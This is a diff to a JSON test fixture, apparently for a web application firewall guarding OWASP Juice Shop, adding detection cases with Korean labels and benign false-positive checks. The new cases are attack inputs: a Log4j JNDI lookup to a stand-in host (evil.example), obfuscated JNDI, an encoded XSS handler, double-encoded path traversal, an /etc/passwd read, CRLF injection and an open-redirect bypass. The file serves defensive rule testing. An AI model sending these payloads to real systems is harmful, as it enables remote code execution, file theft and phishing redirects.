@@ -107,6 +107,48 @@
       "expected_rule_id": "R-023",
       "url_path": "/",
       "url_query": "q=0%3Bvar%20date=new%20Date%28%29%3B%20do%7Bc%20=%20new%20Date%28%29%3B%7Dwhile%28c-date%3C10000%29"
+    },
+    {
+      "name": "Log4j 부분 인코딩($%7Bjndi:ldap://)",
+      "expected_rule_id": "R-012",
+      "url_path": "/",
+      "url_query": "q=$%7Bjndi:ldap://evil.example/a%7D"
+    },
+    {
+      "name": "Log4j 중첩 난독화(${${::-j}})",
+      "expected_rule_id": "R-012",
+      "url_path": "/",
+      "url_query": "q=${${::-j}}"
+    },
+    {
+      "name": "XSS 인코딩 핸들러+prompt(onerror%3Dprompt%281%29)",
+      "expected_rule_id": "R-007",
+      "url_path": "/",
+      "url_query": "q=onerror%3Dprompt%281%29"
+    },
+    {
+      "name": "Path Traversal 이중 인코딩(..%252f)",
+      "expected_rule_id": "R-008",
+      "url_path": "/static/..%252f..%252fetc/hosts",
+      "url_query": null
+    },
+    {
+      "name": "LFI 슬래시 인코딩(%2Fetc%2Fpasswd)",
+      "expected_rule_id": "R-008",
+      "url_path": "/",
+      "url_query": "file=%2Fetc%2Fpasswd"
+    },
+    {
+      "name": "CRLF 이중 인코딩(%250d%250a)",
+      "expected_rule_id": "R-015",
+      "url_path": "/",
+      "url_query": "q=foo%250d%250a"
+    },
+    {
+      "name": "Open Redirect 공식 GitHub 도메인 우회 시도",
+      "expected_rule_id": "R-024",
+      "url_path": "/redirect",
+      "url_query": "to=https://github.com/juice-shop/juice-shop.evil.example"
     }
   ],
   "normals": [
@@ -184,6 +226,22 @@
       "name": "사과 주스",
       "url_path": "/rest/products/search",
       "url_query": "q=%EC%82%AC%EA%B3%BC%20%EC%A3%BC%EC%8A%A4"
+    },
+    {
+      "name": "id 쿠키 헤더(; id=123)",
+      "url_path": "/rest/products/search",
+      "url_query": "q=apple",
+      "http_headers": "host: juice-shop\nuser-agent: Mozilla/5.0\ncookie: session=abc; id=123"
+    },
+    {
+      "name": "photo=https:// 파라미터(to= 부분 일치 아님)",
+      "url_path": "/api/profile",
+      "url_query": "photo=https://cdn.example/avatar.png"
+    },
+    {
+      "name": "Juice Shop 공식 GitHub 리다이렉트 링크",
+      "url_path": "/redirect",
+      "url_query": "to=https://github.com/juice-shop/juice-shop"
     }
   ]
 }
